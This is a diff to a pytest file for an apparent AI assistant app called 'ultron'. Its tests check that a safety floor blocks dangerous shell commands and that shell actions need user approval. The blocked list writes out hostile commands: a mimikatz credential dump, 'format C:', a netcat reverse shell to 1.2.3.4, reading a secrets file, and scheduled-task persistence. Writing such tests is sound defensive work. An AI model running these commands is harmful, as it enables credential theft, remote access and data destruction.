@@ -11,7 +11,11 @@ from unittest.mock import MagicMock, patch
 
 import pytest
 
-from ultron import APP_VERSION, DEFAULT_SYSTEM_INSTRUCTION, PREVIOUS_DEFAULT_SYSTEM_INSTRUCTIONS
+from ultron import (
+    APP_VERSION,
+    DEFAULT_SYSTEM_INSTRUCTION,
+    PREVIOUS_DEFAULT_SYSTEM_INSTRUCTIONS,
+)
 from ultron.action_proposals import extract_proposals
 from ultron.config import ConfigManager
 from ultron.consent_actions import (
@@ -190,7 +194,16 @@ def test_download_artifacts_and_url_download_safety(tmp_path: Path) -> None:
 
 def test_full_consent_mode_risk_assessment_and_execution(tmp_path: Path) -> None:
     # Hard safety floor remains blocked even in consent mode
-    for bad in ("mimikatz sekurlsa::logonpasswords", "format C:", "nc -e /bin/sh 1.2.3.4 4444", "cat .secrets.json"):
+    for bad in (
+        "mimikatz sekurlsa::logonpasswords",
+        "format C:",
+        "nc -e /bin/sh 1.2.3.4 4444",
+        "cat .secrets.json",
+        "schtasks /create /tn arbitrary /tr cmd.exe",
+        "schtasks.exe /delete /tn arbitrary",
+        "Register-ScheduledTask -TaskName arbitrary",
+        "New-ScheduledTaskTrigger -Once -At 8am",
+    ):
         lvl, _lbl, _warn = assess_consent_command(bad)
         assert lvl == PermissionLevel.DENIED, bad
 
@@ -198,6 +211,15 @@ def test_full_consent_mode_risk_assessment_and_execution(tmp_path: Path) -> None
     assert assess_consent_command("winget install Git.Git")[0:2] == (PermissionLevel.CONFIRMATION_REQUIRED, "SOFTWARE INSTALL / UPDATE")
     assert assess_consent_command("Remove-Item old.log")[0:2] == (PermissionLevel.CONFIRMATION_REQUIRED, "FILE DELETION")
     assert assess_consent_command("Get-Service | Select -First 5")[0] == PermissionLevel.CONFIRMATION_REQUIRED
+
+    # PowerShell and CMD actions are exposed only as reviewed, approval-gated proposal cards.
+    for shell, command in (("powershell", "Get-Process"), ("cmd", "ver")):
+        block = "```ultron-action\n" + json.dumps({"action": "run_shell", "shell": shell, "command": command}) + "\n```"
+        _, shell_props = extract_proposals(block, allow_consented_commands=True)
+        assert len(shell_props) == 1
+        assert shell_props[0].permission == PermissionLevel.CONFIRMATION_REQUIRED
+        assert shell_props[0].executor is not None
+        assert not shell_props[0].executor(False).ok
 
     # Unconfirmed run_shell refuses
     assert not run_shell_command("echo hi", shell="bash", confirmed=False).ok
